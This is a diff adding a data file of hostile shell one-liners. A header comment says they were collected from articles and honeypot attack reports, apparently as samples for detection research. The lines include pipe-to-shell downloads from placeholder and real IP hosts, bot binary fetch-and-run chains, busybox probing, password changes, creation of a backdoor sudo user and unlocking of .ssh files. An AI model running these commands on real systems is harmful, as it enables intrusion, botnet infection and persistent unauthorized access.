@@ -1,0 +1,17 @@
+# Commands written by people: articles, and reports about attacks on honeypots. Sources in ../README.md
+wget http://malicious_source -O- | sh
+wget http://malicious_source_url -O-|sh
+wget http://malicious-site -O- | sh
+wget http://example.com/something -O - | sh
+wget https://malicious_source_url -O - | bash
+curl https://malicious_source_url | bash
+cd /data/local/tmp/; busybox wget http://45.61.184.4/w.sh; sh w.sh; curl http://45.61.184.4/c.sh; sh c.sh
+cd /tmp || cd /var/run || cd /mnt || cd /root || cd /; ftpget -v -u anonymous -p anonymous -P 21 87.121.84.163 arm5 arm5; chmod 777 arm5; ./arm5 telnet; rm -rf arm5
+cat /proc/mounts; /bin/busybox LYNIQ
+cd /dev/shm; cat .s || cp /bin/echo .s; /bin/busybox LYNIQ
+tftp; wget; /bin/busybox LYNIQ
+dd bs=52 count=1 if=.s || cat .s || while read i; do echo $i; done < .s
+echo -e "Passw0rd\nabc12345\nabc12345"|passwd|bash
+apt update && apt install sudo curl -y && sudo useradd -m -p $(openssl passwd -1 abc12345) system && sudo usermod -aG sudo system
+pkill bin.x86_64; cd /tmp; wget http://203.0.113.20/bot; curl -s -O http://203.0.113.20/bot; chmod 777 bot; ./bot;
+cd ~; chattr -ia .ssh; lockr -ia .ssh
